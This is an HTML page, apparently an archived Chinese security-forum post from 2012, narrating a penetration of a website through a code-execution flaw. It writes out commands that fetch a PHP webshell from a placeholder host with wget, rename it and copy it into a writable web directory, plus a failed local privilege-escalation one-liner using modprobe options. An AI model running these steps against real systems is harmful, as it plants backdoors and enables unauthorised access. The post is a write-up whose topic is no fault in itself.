@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>记一次Code execution渗透</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>记一次Code execution渗透</h1>
+
+<div class="meta">
+
+作者：妖妖灵
+
+<br>
+
+发布时间：2012-12-04 04:16:04
+
+<br>
+
+浏览：6200
+
+&nbsp;&nbsp;
+
+评论：21
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">记一次Code execution渗透</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-04 04:16:04</span>
+<span class="meta_comments"><a href="articles-21140.html#comments">21</a></span>
+                        <span class="meta_author"><a href="members-profile-5857.html" title="妖妖灵" rel="author" class="article-meta-data"><i class="fa fa-user"></i>妖妖灵</a></span>
+                        <span class="meta_eyes">6200</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font color="Red"><font size="6">前言：每天起床开电脑，第一件事就是习惯性的访问t00ls，真是墙倒众人推啊。人性不管在生活，还是互联网都是一样。本文没什么技术含量。真心+真心，只希望t00ls好起来，加点人气。那些势力狗，也会早点回来。转载请注明t00ls，不然你死全家</font></font><br>
+<br>
+把当时渗透的思路和过程写完，申请个精华应该是可以的。忽略各种没必要写的，直捣黄龙。重在分享，不在乎别的了。弯路我走了，以后大家遇到就不用走了<br>
+<br>
+<font color="Red"><font size="4">0x01</font></font><br>
+id<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/1212040240956a4ed1ba3b65b4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/1212040240956a4ed1ba3b65b4.jpg" class="size-full visible animated" width="480px"></a></div><br>
+nobody，干不了什么。先搞个webshell吧<br>
+<br>
+<font color="Red"><font size="4">0x02</font></font><br>
+wget -p /tmp <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.test.com%2F1.txt" target="_blank">http://www.test.com/1.txt</a>&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//php脚本，肯定是不能直接下载的。只能等下mv重命名<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/12120403079155659221229f7c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/12120403079155659221229f7c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+mv /tmp/1.txt /tmp/1.php&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//当前路径不是tmp目录，所以要加路径。一次只能执行一个命令，再执行另外一个命令的话，等于刷新网页了。所以不能cd到tmp<br>
+<br>
+<font color="Red"><font size="4">0x03</font></font><br>
+上传图片目录，都是可写的。一般把后门cp到图片目录下就行了。<br>
+但是大网站，有单独的图片服务器。分离开来了，所以是不行的。<br>
+只有找web下可写的目录<br>
+ls -la /home/web/<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/121204040261fe011ce7d43ec6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/121204040261fe011ce7d43ec6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font color="Red"><font size="4">0x04</font></font><br>
+cp /tmp/1.php /home/web/1.php<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/1212040404aba6bbed5216bc9a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/1212040404aba6bbed5216bc9a.jpg" class="size-full visible animated" width="282px"></a></div><br>
+<br>
+小菜写了几个小时，到最后被我缩短再缩短。只留下了这个漏洞总结的东西。<br>
+<br>
+2.6.18-164.15.1.el5&nbsp;&nbsp;2010 64位 的提权，大家有成功过的分享出来一下。<br>
+<br>
+GNU C library dynamic linker $ORIGIN expansion Vulnerability&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//nobody 肯定是不行的<br>
+printf "install uprobes /bin/sh" &gt; exploit.conf; MODPROBE_OPTIONS="-C exploit.conf" staprun -u whatever&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //失败</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/58/57_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5857.html"><span>妖妖灵</span></a><span class="posts">106篇文章</span><span class="posts">1890篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
